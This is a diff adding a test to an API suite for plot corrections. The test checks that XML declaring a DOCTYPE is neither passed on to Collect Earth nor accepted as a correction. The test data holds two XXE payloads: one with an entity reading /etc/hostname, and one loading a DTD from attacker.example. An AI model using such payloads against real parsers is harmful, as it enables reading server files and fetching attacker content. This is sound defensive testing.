@@ -155,6 +155,20 @@ describe('corrections', () => {
     expect((await call('GET', '/my-corrections', projectToken)).statusCode).toBe(403);
   });
 
+  it('no XML that declares a DOCTYPE reaches Collect Earth, nor is kept as a correction (Collect Earth would resolve its entities)', async () => {
+    await call('POST', '/quality/decisions:apply', owner.token, { plots: ['1'], decision: 'correct', assign: [maria.userId] });
+    // A record stored before the server refused them
+    const stored = (await ctx.store.getRecord(pid, '1,1', 'ana'))!;
+    await ctx.store.putRecord({ ...stored, xml: '<!DOCTYPE plot [<!ENTITY x SYSTEM "file:///etc/hostname">]><plot><id>1</id>&x;</plot>' });
+    const answers = (await call('GET', '/my-corrections', maria.token)).json().plots[0].answers as { operator: string; xml: string | null }[];
+    expect(answers.map((a) => [a.operator, a.xml])).toEqual([
+      ['ana', null],
+      ['ben', '<plot><id>1</id><by>ben</by></plot>'],
+    ]);
+    const correction = { recordKey: '1,1', xml: '<!DOCTYPE plot SYSTEM "http://attacker.example/x.dtd"><plot/>', summary: { [LAND_USE]: 'C' }, baseOperator: 'ana' };
+    expect((await call('PUT', '/corrections/1', maria.token, correction)).statusCode).toBe(400);
+  });
+
   it('a correction: kept by whom it is assigned to, the plot\'s final answer in the export; refused when no longer theirs or no longer to correct', async () => {
     await call('POST', '/quality/decisions:apply', owner.token, { plots: ['1', '4'], decision: 'correct', assign: [maria.userId] });
     // A question left blank comes as null, as Collect Earth's JSON has it (found in the real run): a blank, not a refusal
